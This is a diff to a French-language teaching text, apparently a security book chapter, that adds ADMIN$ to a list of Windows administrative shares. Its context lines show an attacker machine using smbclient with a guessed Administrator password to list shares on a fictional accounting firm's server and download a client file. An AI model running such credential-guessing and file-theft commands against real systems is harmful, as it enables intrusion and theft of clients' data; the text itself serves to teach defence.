@@ -97,7 +97,7 @@ root@pc-pirate:~# smbclient -L //192.168.20.10 -U marie%Compta2020
 SMB1 disabled -- no workgroup available
 ```
 
-Le partage `Compta` est là, avec les partages administratifs `C$` et `IPC$` que Windows crée tout seul (nous y reviendrons au chapitre 8). Reste à essayer le compte `Administrator`, avec le mot de passe devinable qui a causé tous les malheurs du cabinet, et à emporter le fichier des clients :
+Le partage `Compta` est là, avec les partages administratifs `ADMIN$`, `C$` et `IPC$` que Windows crée tout seul (nous y reviendrons au chapitre 8). Reste à essayer le compte `Administrator`, avec le mot de passe devinable qui a causé tous les malheurs du cabinet, et à emporter le fichier des clients :
 
 ```console
 root@pc-pirate:~# smbclient //192.168.20.10/Compta -U Administrator%Arpege2020 -c 'get clients.csv /tmp/clients.csv'
